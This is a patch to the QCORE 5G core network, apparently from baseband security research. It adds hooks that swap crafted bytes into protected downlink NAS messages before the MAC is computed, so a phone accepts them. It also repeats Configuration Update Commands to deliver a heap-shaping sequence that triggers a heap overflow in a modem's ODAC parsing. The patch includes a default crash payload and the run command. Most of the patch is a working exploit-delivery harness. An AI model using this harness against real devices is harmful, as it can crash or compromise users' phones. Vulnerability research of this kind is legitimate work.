@@ -1,0 +1,297 @@
+From: basescope OTA campaign <quectel@localhost>
+Subject: [PATCH] qcore: nas-seq delivery for the ODAC heap overflow (nasprot-odac-crash)
+
+Reproduces: ngmm_odac_defs_per_plmn_struct_unpack -> osa_buff_mngr_common.c:75
+            exp=kal buffer header is overwritten  (the allocator's adjacent-write detector)
+Payload:    222 B + 30 B + 222 B -- see ../10_odac_heap_overflow.env
+Run:        QCORE_NAS_INJECT=1 QCORE_NAS_INJECT_SKIP=2 QCORE_NAS_INJECT_REPEAT=3 \
+            QCORE_NAS_INJECT_HEX=<msg0> _HEX2=<msg1> _HEX3=<msg0>
+
+This patches QCORE, not srsRAN: the messages are protected NAS and a gNB holds no NAS keys.
+Two capabilities, both inert unless their env vars are set:
+
+  _HEX2/_HEX3            serve a SEQUENCE across successive protected DL NAS sends.  The
+                         finding needs allocate-high / free / re-allocate-into-the-hole in
+                         ONE session; the shaping is in the order (msg0 == msg2 exactly).
+  _REPEAT=<n>            perform_configuration_update sends the command n times.  qcore
+                         otherwise sends ONE Configuration Update Command per attach, and
+                         the other two protected slots cannot be used -- replacing the
+                         Security Mode Command or Registration Accept kills the
+                         registration the vector needs to have completed.
+
+Also included: a QCORE_PREBUILT_EBPF escape hatch in qcore/build.rs.  The eBPF userplane
+needs `cargo +nightly -Z build-std` for bpfel-unknown-none plus bpf-linker and LLVM, none
+of which the test host has; these research builds do not touch the eBPF program, so
+reusing the object from a previous build of the same sources is sound.  Unset -> the build
+is byte-for-byte unchanged.
+
+NOTE: supersedes the qcore hook in patches/04.  Apply one at a time.
+---
+diff --git a/5g-libs/nas/src/nas_context.rs b/5g-libs/nas/src/nas_context.rs
+index c3ef27c..17a5ec0 100644
+--- a/5g-libs/nas/src/nas_context.rs
++++ b/5g-libs/nas/src/nas_context.rs
+@@ -5,6 +5,122 @@ use oxirush_nas::{
+     messages::Nas5gsSecurityHeader,
+ };
+ use security::nia2::calculate_nia2_mac;
++use std::sync::atomic::{AtomicUsize, Ordering};
++use std::sync::OnceLock;
++
++/// Research harness: env-gated replacement of the INNER plaintext of a protected DL NAS
++/// message, for replaying basescope `key=nas` reproducers over the air.
++///
++/// The substitution happens after the security wrapper is assembled but BEFORE the NIA2
++/// MAC is computed, so the MAC covers the crafted bytes and the UE's integrity check
++/// PASSES. That is the whole point: these vectors are only reachable from a message the
++/// UE accepts as properly protected, and a gNB cannot forge one -- it transports NAS
++/// transparently and holds no NAS keys. The core does.
++///
++///   QCORE_NAS_INJECT=1           master gate (absent/0 -> no effect whatsoever)
++///   QCORE_NAS_INJECT_HEX=<hex>   crafted PLAIN inner NAS message (its own 7e.. header)
++///   QCORE_NAS_INJECT_SKIP=<n>    let n protected DL NAS messages through first (default 0,
++///                                i.e. replace the first one after security activation,
++///                                which is the Registration Accept)
++///
++/// Default payload is basescope `nasprot-cagfree`: the CAG array descriptor whose only
++/// guard is `if (ptr != 0)`, reaching ngmm_cag_info_dealloc.
++/// SEQUENCES (`nas-seq` vectors). Some findings need SEVERAL protected DL NAS messages in a
++/// row and cannot be expressed as one: `nasprot-odac-crash` is a definition that allocates
++/// high, a plain one that frees it, then the SAME definition again reusing the hole -- so
++/// the overflow now has a LIVE block in front of it instead of free heap. The heap shaping
++/// is in the ORDER, so the messages must arrive consecutively in one session.
++///
++///   QCORE_NAS_INJECT_HEX2 / _HEX3   further messages, served on successive protected DL
++///                                   NAS sends after the first fires
++///
++/// Pair with QCORE_NAS_INJECT_REPEAT=<n> (see perform_configuration_update): qcore only
++/// sends ONE Configuration Update Command per attach, and replacing the Security Mode
++/// Command or Registration Accept instead would kill the registration these vectors need
++/// to have completed. REPEAT makes it send the command n times so there are n slots to
++/// serve into.
++fn nas_inject_payload() -> Option<&'static Vec<u8>> {
++    static PAYLOADS: OnceLock<Vec<Vec<u8>>> = OnceLock::new();
++    static SKIP: AtomicUsize = AtomicUsize::new(usize::MAX);
++    static IDX: AtomicUsize = AtomicUsize::new(0);
++
++    let payloads = PAYLOADS.get_or_init(|| {
++        match std::env::var("QCORE_NAS_INJECT") {
++            Ok(v) if v != "0" => {}
++            _ => return Vec::new(),
++        }
++        let parse = |hex: &str| -> Option<Vec<u8>> {
++            if hex.len() % 2 != 0 || hex.is_empty() {
++                return None;
++            }
++            (0..hex.len())
++                .step_by(2)
++                .map(|i| u8::from_str_radix(&hex[i..i + 2], 16).ok())
++                .collect()
++        };
++
++        let mut out: Vec<Vec<u8>> = Vec::new();
++        let first = std::env::var("QCORE_NAS_INJECT_HEX")
++            .unwrap_or_else(|_| "7e00c60100052e0101d31412015001".to_string());
++        for (name, hex) in [
++            ("QCORE_NAS_INJECT_HEX", Some(first)),
++            ("QCORE_NAS_INJECT_HEX2", std::env::var("QCORE_NAS_INJECT_HEX2").ok()),
++            ("QCORE_NAS_INJECT_HEX3", std::env::var("QCORE_NAS_INJECT_HEX3").ok()),
++        ] {
++            let Some(hex) = hex else { continue };
++            match parse(&hex) {
++                Some(b) => out.push(b),
++                None => {
++                    eprintln!("*** NAS INJECTION DISABLED *** {} is not even-length hex", name);
++                    return Vec::new();
++                }
++            }
++        }
++
++        let skip = std::env::var("QCORE_NAS_INJECT_SKIP")
++            .ok()
++            .and_then(|s| s.parse::<usize>().ok())
++            .unwrap_or(0);
++        SKIP.store(skip, Ordering::Relaxed);
++        eprintln!(
++            "*** NAS INJECTION ARMED *** {} message(s) ({} bytes) start replacing the inner \
++             plaintext at protected DL NAS message #{} (0-based); the MAC is computed over the \
++             crafted bytes so the UE accepts them",
++            out.len(),
++            out.iter().map(|p| p.len().to_string()).collect::<Vec<_>>().join("+"),
++            skip
++        );
++        out
++    });
++
++    if payloads.is_empty() {
++        return None;
++    }
++
++    // Consume the skip budget, then serve the sequence one message per protected DL NAS send.
++    match SKIP.load(Ordering::Relaxed) {
++        usize::MAX => {
++            let i = IDX.load(Ordering::Relaxed);
++            if i < payloads.len() {
++                IDX.store(i + 1, Ordering::Relaxed);
++                eprintln!("*** NAS INJECTION SEQ *** serving message {}/{}", i + 1, payloads.len());
++                Some(&payloads[i])
++            } else {
++                None
++            }
++        }
++        0 => {
++            SKIP.store(usize::MAX, Ordering::Relaxed);
++            IDX.store(1, Ordering::Relaxed);
++            eprintln!("*** NAS INJECTION SEQ *** serving message 1/{}", payloads.len());
++            Some(&payloads[0])
++        }
++        n => {
++            SKIP.store(n - 1, Ordering::Relaxed);
++            None
++        }
++    }
++}
+ 
+ #[derive(Debug, Default, Decode, Encode)]
+ pub struct NasContext {
+@@ -91,6 +207,48 @@ impl NasContext {
+             Nas5gsMessage::protect(*nas, security_header_type, 0, (self.tx_count & 0xff) as u8);
+         let mut nas_bytes = encode_nas_5gs_message(&nas)?;
+ 
++        // Research hook: swap the inner plaintext BEFORE the MAC below is computed, so the
++        // MAC authenticates the crafted bytes. Header is TS 24.501 security-protected:
++        // [0]=EPD [1]=SecurityHeaderType [2..6]=MAC [6]=SeqNum, inner plaintext at [7..].
++        if direction == 1 {
++            // Always log the protected DL NAS schedule when armed: choosing SKIP blind is
++            // how you end up replacing the Registration Accept and killing the very
++            // registration the vector needs to have completed.
++            if std::env::var("QCORE_NAS_INJECT").map(|v| v != "0").unwrap_or(false)
++                || std::env::var("QCORE_NAS_DUMP").map(|v| v != "0").unwrap_or(false) {
++                let inner = if nas_bytes.len() > 7 { &nas_bytes[7..] } else { &[][..] };
++                let hex: String = inner.iter().map(|b| format!("{:02x}", b)).collect();
++                eprintln!(
++                    "*** NAS DL #{} *** protected msg_type=0x{:02x} len={} plaintext={}",
++                    self.tx_count,
++                    inner.get(2).copied().unwrap_or(0),
++                    inner.len(),
++                    hex
++                );
++            }
++            if let Some(crafted) = nas_inject_payload() {
++                const HDR: usize = 7;
++                if nas_bytes.len() >= HDR {
++                    let orig = nas_bytes.len() - HDR;
++                    nas_bytes.truncate(HDR);
++                    nas_bytes.extend_from_slice(crafted);
++                    eprintln!(
++                        "*** NAS INJECTION *** replaced {}-byte inner NAS plaintext with {} crafted \
++                         bytes (tx_count={}); MAC is computed over the crafted bytes",
++                        orig,
++                        crafted.len(),
++                        self.tx_count
++                    );
++                } else {
++                    eprintln!(
++                        "*** NAS INJECTION SKIPPED *** encoded message is only {} bytes, need >= {}",
++                        nas_bytes.len(),
++                        HDR
++                    );
++                }
++            }
++        }
++
+         // Run the MAC calculation over the inner message, which starts at byte 6.
+ 
+         // TS33.501, 6.4.3.1
+@@ -140,7 +298,15 @@ impl NasContext {
+         let nas = if self.security_activated {
+             self.encode_dl_with_integrity(nas)?
+         } else {
+-            encode_nas_5gs_message(&nas)?
++            let b = encode_nas_5gs_message(&nas)?;
++            if std::env::var("QCORE_NAS_DUMP").map(|v| v != "0").unwrap_or(false) {
++                let hex: String = b.iter().map(|x| format!("{:02x}", x)).collect();
++                eprintln!(
++                    "*** NAS DL plain *** msg_type=0x{:02x} len={} plaintext={}",
++                    b.get(2).copied().unwrap_or(0), b.len(), hex
++                );
++            }
++            b
+         };
+         Ok(nas)
+     }
+diff --git a/qcore/build.rs b/qcore/build.rs
+index 1084465..b40d6b0 100644
+--- a/qcore/build.rs
++++ b/qcore/build.rs
+@@ -2,6 +2,22 @@ use anyhow::{Context as _, anyhow};
+ use aya_build::cargo_metadata;
+ 
+ fn main() -> anyhow::Result<()> {
++    // RESEARCH BUILD ESCAPE HATCH: QCORE_PREBUILT_EBPF=<path> copies an already-compiled
++    // eBPF object into OUT_DIR instead of rebuilding it.  The eBPF userplane needs
++    // `cargo +nightly -Z build-std` for bpfel-unknown-none plus bpf-linker (and therefore
++    // LLVM), none of which this host has; the NAS-layer changes these research builds make
++    // do not touch the eBPF program at all, so reusing the object from a previous build of
++    // the SAME sources is sound.  Unset -> normal build, byte-for-byte unchanged.
++    if let Ok(prebuilt) = std::env::var("QCORE_PREBUILT_EBPF") {
++        let out_dir = std::env::var("OUT_DIR").context("OUT_DIR")?;
++        let dst = std::path::Path::new(&out_dir).join("ebpf-userplane-program");
++        std::fs::copy(&prebuilt, &dst)
++            .with_context(|| format!("copying prebuilt eBPF {} -> {}", prebuilt, dst.display()))?;
++        println!("cargo:warning=using prebuilt eBPF object from {}", prebuilt);
++        println!("cargo:rerun-if-env-changed=QCORE_PREBUILT_EBPF");
++        return Ok(());
++    }
++
+     let cargo_metadata::Metadata { packages, .. } = cargo_metadata::MetadataCommand::new()
+         .no_deps()
+         .exec()
+diff --git a/qcore/src/procedures/ue_associated/nas/configuration_update.rs b/qcore/src/procedures/ue_associated/nas/configuration_update.rs
+index aba1868..87368bd 100644
+--- a/qcore/src/procedures/ue_associated/nas/configuration_update.rs
++++ b/qcore/src/procedures/ue_associated/nas/configuration_update.rs
+@@ -6,15 +6,35 @@ impl<'a, B: NasBase> NasProcedure<'a, B> {
+         &mut self,
+         guti: Option<NasFGsMobileIdentity>,
+     ) -> Result<()> {
+-        let command = crate::nas::build::configuration_update_command(
+-            Some(self.api.config().network_display_name.as_bytes()),
+-            guti,
+-        );
+-        self.log_message("<< Nas ConfigurationUpdateCommand");
++        // Research hook: QCORE_NAS_INJECT_REPEAT=<n> sends this command n times.  A `nas-seq`
++        // vector needs SEVERAL protected DL NAS messages back to back in one session -- e.g.
++        // nasprot-odac-crash allocates high, frees, then re-allocates into the hole so the
++        // overflow lands in front of a LIVE block -- and qcore otherwise sends exactly one
++        // Configuration Update Command per attach.  The Security Mode Command and
++        // Registration Accept are not usable as extra slots: replacing either kills the
++        // registration these vectors need to have completed.  Inert (n=1) unless set.
++        let repeat = std::env::var("QCORE_NAS_INJECT_REPEAT")
++            .ok()
++            .and_then(|s| s.parse::<usize>().ok())
++            .filter(|n| *n > 0)
++            .unwrap_or(1);
+ 
+-        // TODO: this is a hack that we don't wait for a response.  See 'ue serialization' design doc for more.
+-        // Instead the response will be received by the dispatch function.
+-        self.send_nas(command).await?;
++        for i in 0..repeat {
++            let command = crate::nas::build::configuration_update_command(
++                Some(self.api.config().network_display_name.as_bytes()),
++                guti.clone(),
++            );
++            if repeat > 1 {
++                self.log_message("<< Nas ConfigurationUpdateCommand (seq)");
++                eprintln!("*** NAS SEQ *** ConfigurationUpdateCommand {}/{}", i + 1, repeat);
++            } else {
++                self.log_message("<< Nas ConfigurationUpdateCommand");
++            }
++
++            // TODO: this is a hack that we don't wait for a response.  See 'ue serialization' design doc for more.
++            // Instead the response will be received by the dispatch function.
++            self.send_nas(command).await?;
++        }
+ 
+         // let _configuration_update_complete = self
+         //     .nas_request(
